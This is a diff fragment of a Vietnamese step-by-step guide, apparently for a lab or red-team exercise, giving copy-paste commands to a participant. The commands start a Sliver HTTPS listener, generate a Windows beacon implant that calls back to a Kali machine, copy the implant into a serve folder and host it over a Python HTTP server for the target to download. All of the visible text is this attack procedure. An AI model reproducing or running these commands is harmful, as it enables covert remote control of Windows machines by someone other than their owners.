@@ -21,8 +21,13 @@ Tài liệu hướng dẫn **từng lệnh copy-paste** cho **Cường (`02` —
    https --lhost 0.0.0.0 --lport 8443
    generate beacon --http https://<IP_ZT_KALI>:8443 --os windows --arch amd64 --seconds 10 --jitter 0 --save /tmp/sliver-implant.exe
    ```
+   
 3. Mở **tab terminal khác** trên Kali để phục vụ file cho Cường tải:
    ```bash
+   sudo install -m 644 \
+  /tmp/sliver-implant.exe \
+  "$HOME/serve/sliver-implant.exe"
+
    cd /tmp && python3 -m http.server 8000
    ```
 
